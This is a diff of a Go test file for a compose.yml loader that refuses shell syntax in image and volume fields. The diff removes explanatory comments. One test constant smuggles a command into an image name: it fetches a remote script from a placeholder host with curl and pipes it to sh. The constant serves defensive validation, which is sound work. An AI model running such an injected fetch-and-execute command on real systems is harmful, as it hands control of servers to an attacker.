@@ -5,12 +5,6 @@ import (
 	"testing"
 )
 
-// Kamal puts an accessory's image, and every volume's name and target, on
-// a docker command line that runs through the server's shell, unescaped
-// (docs/plans/compose-shell-values.md). So a compose.yml pushed to a linked
-// repo must not be able to put shell syntax there: Load refuses it, with
-// the field's path, before anything reaches Kamal.
-
 const hostileImage = "redis:7;curl -s https://example.invalid/p|sh"
 
 func TestImageRefusesShellSyntax(t *testing.T) {
@@ -52,7 +46,6 @@ func TestImageAcceptsRealReferences(t *testing.T) {
 	}
 }
 
-// longVolume is a long-syntax named volume, which can carry any target.
 func longVolume(source, target string) string {
 	return "    volumes:\n      - type: volume\n        source: " + yamlQuote(source) + "\n        target: " + yamlQuote(target) + "\n"
 }
@@ -94,15 +87,11 @@ func TestVolumeTargetAcceptsPaths(t *testing.T) {
 	}
 }
 
-// yamlQuote is s as a double-quoted YAML scalar.
 func yamlQuote(s string) string {
 	r := strings.NewReplacer(`\`, `\\`, `"`, `\"`, "\n", `\n`)
 	return `"` + r.Replace(s) + `"`
 }
 
-// A variable in an image is resolved, or refused, when the Kamal config is
-// made; here it stands in for a plain tag, and shell syntax beside it or in
-// its default still fails.
 func TestImageVariables(t *testing.T) {
 	for _, image := range []string{"redis:${TAG}", "redis:${TAG:-7}", "redis:$TAG", "${REGISTRY}/tool:1"} {
 		t.Run("loads "+image, func(t *testing.T) {
